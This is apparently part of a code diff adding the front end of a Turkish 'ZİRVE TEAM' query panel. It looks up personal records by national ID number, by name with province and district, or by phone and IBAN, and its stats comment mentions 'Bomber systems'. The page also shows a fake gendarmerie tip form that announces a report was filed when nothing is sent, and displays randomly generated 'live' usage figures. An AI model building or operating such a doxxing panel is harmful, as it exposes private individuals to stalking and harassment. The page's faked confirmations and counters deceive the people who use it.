+                                <input type="text" class="form-control" id="${queryType}-soyad" placeholder="Soyad" required>
+                            </div>
+                            <div class="form-group">
+                                <label for="${queryType}-tel">Telefon</label>
+                                <input type="text" class="form-control" id="${queryType}-tel" placeholder="Telefon numarası">
+                            </div>
+                        </div>
+                        <div class="form-group">
+                            <label for="${queryType}-adres">Adres</label>
+                            <input type="text" class="form-control" id="${queryType}-adres" placeholder="Tam adres bilgisi" required>
+                        </div>
+                        <div class="form-group">
+                            <label for="${queryType}-detay"><i class="fas fa-file-alt"></i> İhbar Detayları</label>
+                            <textarea class="form-control" id="${queryType}-detay" placeholder="İhbar detaylarını detaylı bir şekilde yazın..." rows="5" required></textarea>
+                        </div>
+                    `;
+                    break;
+                    
+                default:
+                    // TC gerektiren diğer sorgular için
+                    container.innerHTML = `
+                        <div class="form-group">
+                            <label for="${queryType}-tc"><i class="fas fa-id-card"></i> TC Kimlik No</label>
+                            <input type="text" class="form-control" id="${queryType}-tc" placeholder="TC kimlik numarasını giriniz" maxlength="11" required>
+                        </div>
+                    `;
+            }
+            
+            return container;
+        }
+
+        // Sorgu Submit İşlemi
+        function handleQuerySubmit(queryType) {
+            let params = {};
+            
+            if (queryType === 'adsoyadpro') {
+                const ad = document.getElementById(`${queryType}-ad`).value;
+                const soyad = document.getElementById(`${queryType}-soyad`).value;
+                if (!ad || !soyad) {
+                    alert('Lütfen ad ve soyad giriniz!');
+                    return;
+                }
+                params = { ad, soyad };
+            } 
+            else if (queryType === 'adsoyad') {
+                const ad = document.getElementById(`${queryType}-ad`).value;
+                const soyad = document.getElementById(`${queryType}-soyad`).value;
+                const il = document.getElementById(`${queryType}-il`).value;
+                const ilce = document.getElementById(`${queryType}-ilce`).value;
+                if (!ad || !soyad) {
+                    alert('Lütfen ad ve soyad giriniz!');
+                    return;
+                }
+                params = { ad, soyad, il, ilce };
+            }
+            else if (queryType === 'jandarma-ihbar') {
+                const tc = document.getElementById(`${queryType}-tc`).value;
+                const ad = document.getElementById(`${queryType}-ad`).value;
+                const soyad = document.getElementById(`${queryType}-soyad`).value;
+                const tel = document.getElementById(`${queryType}-tel`).value;
+                const adres = document.getElementById(`${queryType}-adres`).value;
+                const detay = document.getElementById(`${queryType}-detay`).value;
+                
+                if (!tc || !ad || !soyad || !detay) {
+                    alert('Lütfen zorunlu alanları doldurun!');
+                    return;
+                }
+                
+                const ihbarData = {
+                    tc, ad, soyad, telefon: tel, adres, ihbar: detay,
+                    tarih: new Date().toLocaleString('tr-TR'),
+                    ihbarNo: 'IHB-' + Math.floor(Math.random() * 1000000),
+                    sistem: 'ZİRVE TEAM İHBAR SİSTEMİ'
+                };
+                
+                const resultBox = document.getElementById(`${queryType}-result`);
+                const resultContent = resultBox.querySelector('.result-content');
+                resultContent.textContent = 
+                    `✅ İHBAR BAŞARIYLA KAYDEDİLDİ\n\n` +
+                    `==============================\n` +
+                    `İhbar No: ${ihbarData.ihbarNo}\n` +
+                    `Tarih: ${ihbarData.tarih}\n` +
+                    `Sistem: ${ihbarData.sistem}\n` +
+                    `==============================\n\n` +
+                    `📋 ŞAHIS BİLGİLERİ\n` +
+                    `TC: ${ihbarData.tc}\n` +
+                    `Ad Soyad: ${ihbarData.ad} ${ihbarData.soyad}\n` +
+                    `Telefon: ${ihbarData.telefon || 'Belirtilmemiş'}\n` +
+                    `Adres: ${ihbarData.adres || 'Belirtilmemiş'}\n\n` +
+                    `📝 İHBAR DETAYLARI\n` +
+                    `----------------------------------------\n` +
+                    `${ihbarData.ihbar}\n` +
+                    `----------------------------------------\n\n` +
+                    `⚠️ İHBAR DURUMU\n` +
+                    `İhbarınız alınmıştır. En kısa sürede ilgili birimlere iletilecektir.\n` +
+                    `İhbar takip numaranız: ${ihbarData.ihbarNo}`;
+                
+                resultBox.classList.add('active');
+                document.getElementById(`${queryType}-query-form`).reset();
+                return;
+            }
+            else {
+                const tc = document.getElementById(`${queryType}-tc`).value;
+                if (!tc) {
+                    alert('Lütfen TC kimlik numarası giriniz!');
+                    return;
+                }
+                params = { tc };
+            }
+            
+            performQuery(queryType, params);
+        }
+
+        // Sorgu Fonksiyonu
+        async function performQuery(type, params) {
+            let url = apiEndpoints[type];
+            
+            if (type === 'adsoyadpro') {
+                url += `${params.ad}&soyad=${params.soyad}`;
+            } else if (type === 'adsoyad') {
+                url += `${params.ad}&soyad=${params.soyad}`;
+                if (params.il) url += `&il=${params.il}`;
+                if (params.ilce) url += `&ilce=${params.ilce}`;
+            } else {
+                url += params.tc || params.iban || params.site || params.gsm || params.numara;
+            }
+            
+            const resultBox = document.getElementById(`${type}-result`);
+            const resultContent = resultBox.querySelector('.result-content');
+            
+            resultContent.innerHTML = '<div class="loading"></div> Sorgu yapılıyor... Lütfen bekleyin.';
+            resultBox.classList.add('active');
+            
+            try {
+                const response = await fetch(url, {
+                    method: 'GET',
+                    headers: {
+                        'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36',
+                        'Accept': 'application/json',
+                        'Cache-Control': 'no-cache'
+                    }
+                });
+                
+                if (!response.ok) {
+                    throw new Error(`API hatası: ${response.status}`);
+                }
+                
+                const data = await response.json();
+                resultContent.textContent = JSON.stringify(data, null, 2);
+                
+                // Sorgu sayısını arttır
+                const queryCount = parseInt(document.getElementById('totalQueries').textContent.replace(',', ''));
+                document.getElementById('totalQueries').textContent = (queryCount + 1).toLocaleString();
+                
+            } catch (error) {
+                resultContent.textContent = `❌ Sorgu sırasında hata oluştu:\n\n${error.message}\n\n` +
+                                          `API URL: ${url}\n` +
+                                          `Lütfen bilgileri kontrol edip tekrar deneyin.`;
+            }
+        }
+
+        // Canlı İstatistik Güncelleme
+        function updateStats() {
+            const users = Math.floor(Math.random() * 500) + 1700;
+            const queries = Math.floor(Math.random() * 7000) + 23000;
+            
+            document.getElementById('activeUsers').textContent = users.toLocaleString();
+            document.getElementById('totalQueries').textContent = queries.toLocaleString();
+            document.getElementById('activeApis').textContent = Object.keys(apiEndpoints).length + 3; // +3 for Bomber systems
+            
+            setTimeout(updateStats, 15000);
+        }
+
+        // Sayfa Yüklendiğinde
+        document.addEventListener('DOMContentLoaded', function() {
+            // İstatistikleri başlat
+            updateStats();
+            
+            // Zamanı göster
+            function updateTime() {
+                const now = new Date();
+                const timeString = now.toLocaleTimeString('tr-TR', { 
+                    hour: '2-digit', 
+                    minute: '2-digit',
+                    second: '2-digit'
+                });
+                // Footer'a zaman ekle
+                const footer = document.querySelector('.footer p');
+                if (footer) {
+                    footer.innerHTML = `© 2024 ZİRVE TEAM - Sistem Saati: ${timeString}`;
+                }
+            }
+            setInterval(updateTime, 1000);
+            updateTime();
+        });
+    </script>
+</body>
+</html>
